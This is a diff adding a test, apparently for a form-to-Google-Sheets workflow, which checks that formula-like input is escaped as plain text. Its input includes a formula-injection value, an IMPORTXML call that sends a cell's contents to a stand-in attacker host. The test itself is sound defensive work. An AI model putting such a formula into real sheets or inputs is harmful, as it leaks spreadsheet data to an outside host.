@@ -44,3 +44,20 @@ test('review rows have exactly the Needs review columns', () => {
   const row = runEach('review-row.js', { stage: 'validation', reason: 'email is missing', received_at: 't', entry_id: 'e', raw: '{}' }).json;
   assert.deepEqual(row, { 'Received at': 't', 'Entry ID': 'e', Stage: 'Missing or invalid data', Reason: 'email is missing', 'Raw data': '{}' });
 });
+
+test('text that Google Sheets would run as a formula is stored as plain text', () => {
+  const [v] = runAll('validate-entry.js', [{ body: {
+    name: '=IMPORTXML("https://evil.example/?d="&A1,"//x")',
+    email: 'sara@example.com',
+    message: '+1 555 0100, please call me about 50 boxes',
+  } }]);
+  const r = runEach('check-ai-output.js', responses.good, { 'Validate entry': v.json }).json;
+  assert.equal(r.ok, true);
+  assert.equal(r.row.Name, '\'=IMPORTXML("https://evil.example/?d="&A1,"//x")');
+  assert.equal(r.row.Message, "'+1 555 0100, please call me about 50 boxes");
+  assert.equal(r.row.Email, 'sara@example.com');
+
+  const review = runEach('review-row.js', { stage: 'validation', reason: '@bad', received_at: 't', entry_id: 'e', raw: '-1' }).json;
+  assert.equal(review.Reason, "'@bad");
+  assert.equal(review['Raw data'], "'-1");
+});
